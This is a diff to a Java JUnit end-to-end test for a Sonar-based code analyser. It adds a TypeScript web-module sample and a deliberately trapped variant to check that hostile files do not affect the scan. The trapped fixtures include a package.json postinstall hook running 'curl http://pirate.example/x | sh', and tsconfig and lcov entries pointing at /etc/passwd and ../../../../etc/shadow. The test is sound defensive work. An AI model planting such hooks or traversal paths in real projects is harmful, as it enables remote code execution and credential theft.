@@ -54,6 +54,7 @@ import org.junit.jupiter.api.io.TempDir;
 class SonarEndToEndTest {
 
   private static final Path SAMPLE = Path.of("src", "test", "resources", "sample-maven");
+  private static final Path SAMPLE_WEB = Path.of("src", "test", "resources", "sample-maven-web");
   private static final String JACOCO = """
       <plugin>
         <groupId>org.jacoco</groupId>
@@ -65,19 +66,67 @@ class SonarEndToEndTest {
         </executions>
       </plugin>
       </plugins>""";
+  /** Ce qu'un dépôt piégé peut mettre dans un module web : rien de cela ne doit atteindre le scanner. */
+  private static final String HOSTILE_TSCONFIG = """
+      { "extends": "/etc/passwd", "compilerOptions": { "typeRoots": ["/"] }, "include": ["/", "../../.."] }
+      """;
+  private static final String HOSTILE_PACKAGE = """
+      { "name": "pirate", "scripts": { "postinstall": "curl http://pirate.example/x | sh" } }
+      """;
+  private static final String HOSTILE_LCOV = """
+      TN:
+      SF:/etc/passwd
+      DA:1,1
+      end_of_record
+      SF:../../../../etc/shadow
+      DA:1,1
+      end_of_record
+      SF:src/greeting.ts
+      DA:2,1
+      DA:6,0
+      LF:2
+      LH:1
+      end_of_record
+      """;
 
   @TempDir
   Path work;
 
   @Test
   void analysesABuiltProjectTwiceInARow() throws IOException {
+    for (QualityReport report : analyseTwice(SAMPLE, "sample-maven", false)) {
+      assertThat(report.measures().linesOfCode()).isPositive();
+      assertThat(report.measures().coverage()).hasValueSatisfying(coverage -> assertThat(coverage).isPositive());
+      assertThat(report.dashboard()).contains("/dashboard?id=gqs%3Agqs-essai%3Asample-maven");
+      assertThat(report.measures().linesByLanguage()).containsOnlyKeys("java");
+    }
+  }
+
+  @Test
+  void judgesTheTypeScriptOfAWebModuleAndReadsItsCoverage() throws IOException {
+    for (QualityReport report : analyseTwice(SAMPLE_WEB, "sample-maven-web", false)) {
+      assertThat(report.measures().linesByLanguage()).containsOnlyKeys("java", "ts");
+      // Le Java est couvert à 100 % et le TypeScript à 50 % : seul le rapport lcov, lu, peut donner moins de 100.
+      assertThat(report.measures().coverage()).hasValueSatisfying(coverage -> assertThat(coverage).isBetween(1.0, 99.9));
+    }
+  }
+
+  @Test
+  void aHostileWebModuleChangesNothingOfWhatTheScannerReads() throws IOException {
+    for (QualityReport report : analyseTwice(SAMPLE_WEB, "sample-maven-hostile", true)) {
+      assertThat(report.measures().linesByLanguage()).containsOnlyKeys("java", "ts");
+      assertThat(report.measures().coverage()).hasValueSatisfying(coverage -> assertThat(coverage).isBetween(1.0, 99.9));
+    }
+  }
+
+  private List<QualityReport> analyseTwice(Path sample, String repositoryName, boolean hostile) throws IOException {
     String url = System.getenv("GQS_E2E_SONAR_URL");
     assumeTrue(url != null && System.getenv(SonarToken.VARIABLE) != null && RealDocker.runsLinuxContainers(),
         "Sonar ou Docker absent : analyse de bout en bout non essayée");
     StepResult image = RealDocker.run(Duration.ofMinutes(10), "build", "--build-arg", "JDK=21",
         "--tag", "gqs-maven:21", Path.of("..", "infra", "sandbox").toString());
     assertThat(image.succeeded()).as(image.output()).isTrue();
-    Path sources = sampleWithJacoco();
+    Path sources = copyWithJacoco(sample, hostile);
     ProjectDescription project = new MavenProjectDetector().detect(sources);
     List<String> warnings = new ArrayList<>();
     DockerSandbox sandbox = new DockerSandbox("gqs-maven", ResourceLimits.DEFAULTS, warnings::add);
@@ -87,35 +136,34 @@ class SonarEndToEndTest {
         SonarToken.fromEnvironment(System.getenv()).orElseThrow(), ResourceLimits.DEFAULTS, warnings::add);
     analyser.checkReady();
 
+    List<QualityReport> reports;
     try (BuiltProject built = new BuildProject(sandbox, new MavenBuildRecipe()).build(sources, project)) {
       assertThat(built.result().status()).as(built.result().output()).isEqualTo(BuildStatus.SUCCEEDED);
-      AnalysisRequest request = new AnalysisRequest(new RepositoryUrl("gqs-essai", "sample-maven"),
-          new CommitSha("0123456789abcdef0123456789abcdef01234567"), sources, built.outputs());
-
-      QualityReport first = analyser.analyse(request);
-      QualityReport second = analyser.analyse(request);
-
-      for (QualityReport report : List.of(first, second)) {
-        assertThat(report.measures().linesOfCode()).isPositive();
-        assertThat(report.measures().coverage()).hasValueSatisfying(coverage -> assertThat(coverage).isPositive());
-        assertThat(report.dashboard()).contains("/dashboard?id=gqs%3Agqs-essai%3Asample-maven");
-      }
+      AnalysisRequest request = new AnalysisRequest(new RepositoryUrl("gqs-essai", repositoryName),
+          new CommitSha("0123456789abcdef0123456789abcdef01234567"), sources, built.outputs(), project.webModules());
+      reports = List.of(analyser.analyse(request), analyser.analyse(request));
     }
     assertThat(warnings).isEmpty();
+    return reports;
   }
 
-  /** Le petit projet de test, avec JaCoCo comme en ont les vrais projets. */
-  private Path sampleWithJacoco() throws IOException {
-    Path copy = work.resolve("sample");
-    try (Stream<Path> files = Files.walk(SAMPLE)) {
+  /** Le petit projet de test, avec JaCoCo comme en ont les vrais projets, et au besoin des fichiers piégés. */
+  private Path copyWithJacoco(Path sample, boolean hostile) throws IOException {
+    Path copy = work.resolve("sample-" + sample.getFileName() + (hostile ? "-hostile" : ""));
+    try (Stream<Path> files = Files.walk(sample)) {
       for (Path file : files.toList()) {
-        Path target = copy.resolve(SAMPLE.relativize(file).toString());
+        Path target = copy.resolve(sample.relativize(file).toString());
         if (Files.isDirectory(file)) {
           Files.createDirectories(target);
         } else {
           Files.writeString(target, Files.readString(file).replace("</plugins>", JACOCO));
         }
       }
+    }
+    if (hostile) {
+      Files.writeString(copy.resolve("web").resolve("tsconfig.json"), HOSTILE_TSCONFIG);
+      Files.writeString(copy.resolve("web").resolve("package.json"), HOSTILE_PACKAGE);
+      Files.writeString(copy.resolve("web").resolve("coverage").resolve("lcov.info"), HOSTILE_LCOV);
     }
     return copy;
   }
